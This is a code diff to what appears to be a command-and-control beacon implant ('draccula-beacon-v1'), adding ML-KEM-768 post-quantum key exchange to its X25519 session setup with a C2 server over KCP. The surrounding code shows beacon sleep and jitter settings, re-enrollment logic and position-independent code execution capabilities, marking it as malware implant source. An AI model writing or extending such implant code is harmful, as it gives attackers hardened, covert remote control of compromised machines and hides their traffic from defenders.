@@ -459,26 +459,32 @@ fn instance_seed(id_arg: str) -> Vec<u8> needs { std.sys.Fs, std.sys.Env, std.sy
     std.bytes.of_str(hex)
 }
 
-// One beacon run's enrollment link: PSK key for Hello/HelloAck, then a per-session
-// key derived from X25519(beacon_sk, server_pub) for everything after.
+// One beacon run's enrollment link: PSK key for Hello/HelloAck, then a hybrid
+// per-session key from X25519(beacon_sk, server_pub) + ML-KEM-768 decaps for
+// everything after.
 struct Link {
     session_id: u64,
     psk: c2.wire.Session,
     sess: Option<c2.wire.Session>,
     sk: [u8; 32],
     pk: [u8; 32],
+    pk_kem: [u8; 1184],
+    dk_kem: [u8; 2400],
     established: bool,
 }
 
 fn new_link(psk: str) -> Link needs { std.sys.Random } fails { std.os.Errno } {
     let sid = c2.wire.random_u64()?
     let (sk, pk) = c2.wire.gen_keypair()?
+    let (pk_kem, dk_kem) = c2.mlkem.keygen()?
     Link {
         session_id: sid,
         psk: c2.wire.Session.new(sid, c2.wire.derive_psk_key(psk, sid)),
         sess: .None,
         sk,
         pk,
+        pk_kem,
+        dk_kem,
         established: false,
     }
 }
@@ -541,8 +547,8 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
     let oa = get_os_arch()
     let seed = instance_seed(id_seed_arg)
     let beacon_id = c2.wire.session_id_from(seed.view_of(), "draccula-beacon-v1")
-    // fresh session id + ephemeral X25519 keypair each run so KCP sequence state
-    // starts clean and every session gets its own key
+    // fresh session id + ephemeral X25519 + ML-KEM-768 keys each run so KCP
+    // sequence state starts clean and every session gets its own key
     let link = new_link(psk)?
     let conv = (link.session_id & 0xFFFF_FFFFu64).to_u32()
 
@@ -565,6 +571,7 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
         sleep_ms: sleep_ms.to_u32(),
         jitter: jitter_pct.to_u8(),
         pub_key: link.pk,
+        kem_pub: link.pk_kem,
     }
     let _ = c2.kcp.send(mut kcp, c2.msg.encode_hello(hello))
 
@@ -618,7 +625,8 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
                         if !link.established {
                             match c2.wire.shared_secret(link.sk, a.server_pub) {
                                 .Some(shared) => {
-                                    let key = c2.wire.session_key(shared, link.pk, a.server_pub, link.session_id)
+                                    let kem_shared = c2.mlkem.decaps(link.dk_kem, a.kem_ct)
+                                    let key = c2.wire.session_key(shared, kem_shared, link.pk, a.server_pub, link.pk_kem, a.kem_ct, link.session_id)
                                     link.sess = .Some(c2.wire.Session.new(link.session_id, key))
                                     link.established = true
                                 },
@@ -663,6 +671,7 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
             conv = (link.session_id & 0xFFFF_FFFFu64).to_u32()
             kcp = c2.kcp.Kcp.new(conv)
             hello.pub_key = link.pk
+            hello.kem_pub = link.pk_kem
             got_ack = false
             last_msg = now64
             last_hello = now64
